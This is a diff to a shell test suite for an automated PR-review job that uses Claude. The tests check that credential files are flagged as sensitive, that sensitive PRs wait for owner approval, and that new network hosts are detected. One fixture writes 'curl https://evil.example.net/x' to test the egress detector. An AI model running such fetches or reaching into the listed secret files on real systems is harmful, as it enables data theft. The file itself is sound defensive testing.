@@ -127,13 +127,13 @@ calls() { grep -c "^$1" "$T/argv" || true; }
              secrets.env ops/cron/doppler-push.sh .env config/credentials.json ops/cron/crontab ops/cron/lib/run-as.sh \
              ops/cron/lib/archon-shim/archon ops/cron/archon-projects.txt \
              ops/cron/ops-pr-review.sh ops/cron/ops-self-update.sh .github/unsafe-change.yml \
-             ops/cron/held-pr-review.sh ops/cron/pr-maintenance-cron.sh \
+             ops/cron/held-pr-review.sh ops/cron/ops-approve.sh \
              ops/cron/lib/held-review.sh ops/cron/lib/owner-digest.sh ops/cron/lib/owner-paths.sh; do
         run ops_review_sensitive <<<"$f"
         [ "$status" -eq 0 ] || { echo "not flagged: $f"; false; }
         [[ "$output" == "$f ("*")" ]]
     done
-    for f in ops/cron/pr-review-cron.sh ops/cron/README.md .github/workflows/deploy.yml \
+    for f in ops/cron/pr-maintenance-cron.sh .env.example ops/cron/pr-review-cron.sh ops/cron/README.md .github/workflows/deploy.yml \
              ops/cron/lib/archon-active-runs.sh ops/cron/tests/pr-hold-label.bats; do
         run ops_review_sensitive <<<"$f"
         [ "$status" -eq 1 ] || { echo "flagged: $f"; false; }
@@ -143,7 +143,7 @@ calls() { grep -c "^$1" "$T/argv" || true; }
 
 @test "egress: a host main does not name is flagged, one it does is not" {
     source <(awk '/^ops_review_new_hosts\(\)/{p=1} p{print} p && /^}$/{p=0}' "$CRON/ops-pr-review.sh")
-    printf '+++ b/ops/cron/x.sh\n+curl https://evil.example.net/x\n+curl https://ntfy.sh/topic\n https://unchanged.example.org\n' > "$T/d"
+    printf '+++ b/ops/cron/x.sh\n+curl https://evil.example.net/x\n+curl https://ntfy.sh/topic\n https://unchanged.example.org\n+  # see https://comment.example.org\n+++ b/README.md\n+see https://docs.example.org\n' > "$T/d"
     run ops_review_new_hosts "$T/d" "$T/live" "$(git -C "$T/live" rev-parse HEAD)"
     [ "$output" = "evil.example.net (new network egress host)" ]
 }
@@ -171,26 +171,27 @@ calls() { grep -c "^$1" "$T/argv" || true; }
 }
 
 # ---------------------------------------------------------------- decisions
-@test "a sensitive PR is never merged: one comment, one entry in the owner's weekly question, no review" {
+@test "a sensitive PR is never merged: one comment, one entry in the owner's queue, no review" {
     mark 500 "$SHA1"; pr 500 "$SHA1" CLEAN ops/cron/lib/trust.sh
     review
     review
     [ "$(calls 'gh pr merge')" -eq 0 ]
     [ "$(calls claude)" -eq 0 ]
     [ "$(calls 'gh pr comment')" -eq 1 ]
-    [ "$(calls curl)" -eq 0 ]
+    [ "$(calls curl)" -eq 1 ]
+    grep -q "^curl .*Needs your approval.*interstellarai.net#500" "$T/argv"
     grep -q "ops/cron/lib/trust.sh (trust, screening or Claude auth)" "$T/comments"
     jq -e --arg s "$SHA1" '.project == "interstellarai.net" and .pr == 500 and .sha == $s and (.verdict | startswith("it touches the sensitive set"))' \
       "$OWNER_DIGEST_STATE/pending/interstellarai.net-500"
 }
 
-@test "a sensitive PR that cannot go into the weekly question gets no comment and is retried" {
+@test "a sensitive PR that cannot go into the owner's queue gets no comment and is retried" {
     mark 500 "$SHA1"; pr 500 "$SHA1" CLEAN ops/cron/lib/trust.sh
     : > "$T/not-a-dir"
     OWNER_DIGEST_STATE="$T/not-a-dir" review
     [ "$(calls 'gh pr comment')" -eq 0 ]
     [ ! -e "$OPS_REVIEW_STATE/reviewed-500" ]
-    [[ "$output" == *"could not comment or add it to the weekly question"* ]]
+    [[ "$output" == *"could not comment or add it to the owner's queue"* ]]
     review
     [ "$(calls 'gh pr comment')" -eq 1 ]
     [ -e "$OPS_REVIEW_STATE/reviewed-500" ]
@@ -363,7 +364,7 @@ calls() { grep -c "^$1" "$T/argv" || true; }
     review
     [ "$(calls claude)" -eq 1 ]
     [ "$(calls sudo)" -eq 0 ]
-    grep -qF 'the review escalated it — looked at it. The owner' "$T/comments"
+    grep -qF 'the review escalated it — looked at it. It waits for the owner' "$T/comments"
 }
 
 @test "a head that moved since the mark is not reviewed" {
@@ -395,6 +396,23 @@ calls() { grep -c "^$1" "$T/argv" || true; }
     review
     [ ! -e "$OPS_REVIEW_STATE/pending-approve" ]
     grep -q "^gh pr merge 501 " "$T/argv"
+}
+
+@test "ops/ commits waiting on main stop merges, not reviews; what passed merges once they are live (#546)" {
+    mkdir -p "$T/work/ops"; echo x > "$T/work/ops/y.sh"
+    git -C "$T/work" add ops; git -C "$T/work" -c user.email=t@t -c user.name=t commit -q -m foreign
+    git -C "$T/work" push -q origin main
+    mark 500 "$SHA1"; pr 500 "$SHA1"
+    mark 501 "$SHA2"; pr 501 "$SHA2"
+    verdict merge
+    review
+    [ "$(calls claude)" -eq 2 ]
+    [ "$(calls 'gh pr merge')" -eq 0 ]
+    [[ "$output" == *"PR #501: skipped: review passed; not merged while ops/ commits on main wait for ops/cron/ops-approve.sh"* ]]
+    git -C "$T/live" pull -q
+    review
+    [ "$(calls claude)" -eq 2 ]
+    [ "$(calls 'gh pr merge')" -eq 2 ]
 }
 
 @test "a review that keeps failing is retried up to the cap, then one ntfy" {
